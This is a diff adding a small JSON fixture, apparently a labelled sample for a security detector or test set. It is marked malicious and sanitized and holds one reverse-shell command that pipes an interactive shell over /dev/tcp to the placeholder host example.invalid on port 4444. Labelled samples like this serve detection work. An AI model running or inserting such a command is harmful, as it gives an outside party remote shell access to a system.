@@ -1,0 +1,15 @@
+{
+  "id": "reverse-shell-001",
+  "category": "reverse_shell",
+  "protocol_hint": "generic",
+  "description": "Non-functional reverse-shell-shaped marker using example.invalid.",
+  "payload": {
+    "command": "sh -i >& /dev/tcp/example.invalid/4444 0>&1",
+    "execution": "disabled_string_only"
+  },
+  "labels": {
+    "malicious": true,
+    "family": "reverse_shell",
+    "sanitized": true
+  }
+}
